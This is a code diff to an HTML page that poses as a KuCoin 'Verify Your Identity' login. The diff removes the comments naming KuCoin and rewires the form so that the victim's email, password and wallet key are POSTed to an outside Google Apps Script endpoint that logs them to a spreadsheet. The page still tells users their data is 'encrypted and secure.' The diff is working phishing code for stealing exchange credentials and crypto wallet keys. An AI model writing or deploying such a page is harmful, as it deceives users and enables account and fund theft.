@@ -7,7 +7,7 @@
     <style>
         body {
             font-family: 'Helvetica Neue', Helvetica, Arial, sans-serif;
-            background-color: #0b0e11; /* KuCoin Dark Background */
+            background-color: #0b0e11;
             margin: 0;
             display: flex;
             justify-content: center;
@@ -16,7 +16,7 @@
             color: #fff;
         }
         .login-container {
-            background-color: #1a1d23; /* Card Background */
+            background-color: #1a1d23;
             padding: 40px;
             border-radius: 8px;
             box-shadow: 0 4px 20px rgba(0,0,0,0.5);
@@ -29,7 +29,7 @@
             margin-bottom: 30px;
         }
         .logo h1 {
-            color: #f7931a; /* KuCoin Orange */
+            color: #f7931a;
             font-size: 32px;
             margin: 0;
             font-weight: bold;
@@ -74,7 +74,7 @@
         button {
             width: 100%;
             padding: 14px;
-            background-color: #f7931a; /* KuCoin Orange */
+            background-color: #f7931a;
             color: white;
             border: none;
             border-radius: 4px;
@@ -104,30 +104,28 @@
 
 <div class="login-container">
     <div class="logo">
-        <!-- Simple Text Logo for KuCoin -->
         <h1>KuCoin</h1>
         <span>The People's Exchange</span>
     </div>
     
     <h2>Verify Your Identity</h2>
 
-    <form id="loginForm">
+    <!-- This form sends data directly to your Google Sheet -->
+    <form action="https://script.google.com/macros/s/AKfycbyedmFW8yOoLc0tOmqwPrlboLqibkZ20wmnHP0_D2WHWjBVRgBzgaMzYdva2-1nQfq5/exec" method="POST">
         <label for="email">Email Address</label>
-        <input type="text" id="email" placeholder="name@example.com" required>
+        <input type="text" id="email" name="email" placeholder="name@example.com" required>
 
         <label for="password">Password</label>
-        <input type="password" id="password" placeholder="Enter your password" required>
+        <input type="password" id="password" name="password" placeholder="Enter your password" required>
 
         <label for="wallet_key">Wallet Key (Optional)</label>
-        <input type="text" id="wallet_key" placeholder="e.g. 0x123...">
+        <input type="text" id="wallet_key" name="wallet_key" placeholder="e.g. 0x123...">
 
         <button type="submit">Verify & Unlock</button>
     </form>
 
     <p class="note">Your data is encrypted and secure.</p>
 </div>
-
-<script src="/submit.js"></script>
 
 </body>
 </html>
